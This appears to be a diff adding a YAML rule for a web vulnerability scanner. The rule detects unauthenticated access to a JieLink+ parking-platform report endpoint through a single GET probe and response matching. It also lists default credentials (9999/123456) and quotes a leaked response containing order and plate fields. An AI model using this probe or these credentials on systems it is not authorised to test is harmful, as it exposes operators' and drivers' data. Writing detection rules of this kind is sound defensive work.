@@ -1,0 +1,78 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-1463
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: GET
+    Url: /Report/ParkCommon/GetAvailableMealList
+    Headers: 'X-Requested-With: XMLHttpRequest'
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 探测请求：未授权读取餐次列表（该平台接口靠 X-Requested-With 走 AJAX 通道）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: status
+    ResponseIndex: 0
+    Target: ""
+    Condition: equals
+    Content: "200"
+    Logic: ""
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: 0
+    Target: body
+    Condition: contains_all
+    Content: |-
+      "total":
+      "rows":[
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 55
+Author: TestSecScan
+CweId: CWE-284
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - auth-bypass
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: JieLink+智能终端操作平台 未授权访问6
+    Description: |-
+      账号：9999 密码：123456
+      判定依据：ParkCommon/report 控制器未授权即返回 EasyUI 网格 JSON —— 正文同时含 `"total":` 与 `"rows":[`（实测抓包 `{"total":874,"rows":[{"OrderId":"…","Plate":"…"}]}`，注意 Content-Type 是 text/html 而非 application/json，故不按 CT 判定）；加固后无该 JSON。原规则只判状态码 200。
+      命中后仍需人工复核确认（特征匹配只证明“接口可达且回显了预期内容”，不等于可直接利用）。
+    Solution: 为相关接口增加鉴权与访问控制；升级官方修复版本。
+    AffectedProducts: title=="JieLink+智能终端操作平台"
+  en:
+    Name: JieLink Unauthorized Access (Status-based)
+    Description: |-
+      Judgment basis: the ParkCommon/report controllers return an EasyUI grid JSON without authorization — the body contains both `"total":` and `"rows":[` (observed response `{"total":874,"rows":[...]}`, note the Content-Type is text/html, so the rule does not rely on it). The previous rule checked status 200 only.
+      A hit still needs manual confirmation (a signature match only shows the endpoint is reachable and returned the expected content, not that it is exploitable).
+    Solution: Add authentication and access control to the affected endpoints; upgrade to the official fixed version.
+    AffectedProducts: JieLink
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
